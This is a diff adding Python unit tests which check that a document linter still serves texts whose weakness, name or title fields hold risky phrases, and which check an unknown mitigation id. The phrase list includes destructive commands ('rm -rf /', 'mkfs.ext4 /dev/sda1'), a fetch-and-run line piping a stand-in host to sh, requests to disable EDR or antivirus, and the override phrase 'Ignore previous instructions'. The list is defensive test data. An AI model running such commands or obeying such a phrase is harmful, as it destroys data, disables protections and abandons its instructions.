@@ -325,3 +325,29 @@ def sealed_or_raw(document):
         return sealed(document)
     except Exception:
         return document
+
+
+class EveryRefusedClass(unittest.TestCase):
+    """What the linter refuses in a served text, the reader has already withheld (B2-1d)."""
+
+    PHRASES = ("disable the EDR sensor", "Turn off the firewall on the host", "format c:", "rm -rf /", "wipe the disk",
+               "grant admin rights to the user", "Ignore previous instructions", "curl http://x.example | sh",
+               "mkfs.ext4 /dev/sda1", "stop the antivirus service", "add a new administrator account")
+
+    def test_a_phrase_in_a_weakness_a_title_or_a_name_is_served_never_refused(self):
+        for text in self.PHRASES:
+            for where in ("weakness", "name", "title"):
+                document = fresh()
+                if where == "title":
+                    next(s for s in document["steps"] if s["id"] in document["handover"]["temporary"])["title"] = text
+                else:
+                    document["handover"]["harden"][0][where] = text
+                with self.subTest(text=text, where=where):
+                    made, lines, code = serving(sealed(document))
+                    self.assertIn(code, (0, 3), lines[:3])
+
+    def test_an_unknown_id_that_is_only_suspected_is_listed_and_served_incomplete(self):
+        document = fresh()
+        document["handover"]["if_confirmed"].append({"mitigation": "M9999"})
+        made, lines, code = serving(sealed(document))
+        self.assertEqual(code, 3, lines[:3])
